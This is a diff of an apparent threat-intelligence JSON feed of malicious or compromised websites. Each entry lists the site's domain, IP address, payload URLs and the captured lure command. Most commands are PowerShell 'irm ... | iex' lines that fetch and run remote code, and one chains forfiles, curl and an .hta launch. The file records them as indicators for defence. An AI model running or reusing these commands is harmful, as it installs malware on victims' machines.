@@ -1,5 +1,46 @@
 [
   {
+    "UrlDomain": "testchaina21.gtechweb.au",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxetsfn206d50oml2zvtvasc",
+    "ScannedAt": "2026-12-08T14:59:48.984000+00:00"
+  },
+  {
+    "UrlDomain": "uniseil.pl",
+    "DeliveryUrl": [
+      "gitlab.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "IP": [
+      "77.55.147.54"
+    ],
+    "Related": [],
+    "Payload": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\"",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "ReportId": "cmxets4tj06cm0oml21ruuleo",
+    "ScannedAt": "2026-12-08T14:59:34.958000+00:00"
+  },
+  {
     "UrlDomain": "amusemattebooksanta.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -3186,122 +3227,5 @@
     ],
     "ReportId": "cmx699vbc0ay90oml3g7qsnck",
     "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
-  },
-  {
-    "UrlDomain": "stagingatria.dreamhosters.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "IP": [
-      "66.33.207.14"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-gh-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29937060",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "ReportId": "cmx696cys0awx0omlmpsn6em7",
-    "ScannedAt": "2026-12-02T15:00:37.333000+00:00"
-  },
-  {
-    "UrlDomain": "riverdogsblues.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "IP": [
-      "162.215.248.203"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "ReportId": "cmx696byt0awm0omlf5vmiwhz",
-    "ScannedAt": "2026-12-02T15:00:36.010000+00:00"
-  },
-  {
-    "UrlDomain": "hahn-eng.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "158.106.144.74"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695qgo0av40oml46600ztk",
-    "ScannedAt": "2026-12-02T15:00:08.178000+00:00"
-  },
-  {
-    "UrlDomain": "www.cybernet.co.tz",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "41.222.56.187"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695m350aua0oml6iia04hf",
-    "ScannedAt": "2026-12-02T15:00:02.522000+00:00"
-  },
-  {
-    "UrlDomain": "www.yvmovepaddle.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "IP": [
-      "100.24.213.253"
-    ],
-    "Related": [],
-    "Payload": "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "ReportId": "cmx695fsj0ats0oml527ogzff",
-    "ScannedAt": "2026-12-02T14:59:54.342000+00:00"
   }
 ]
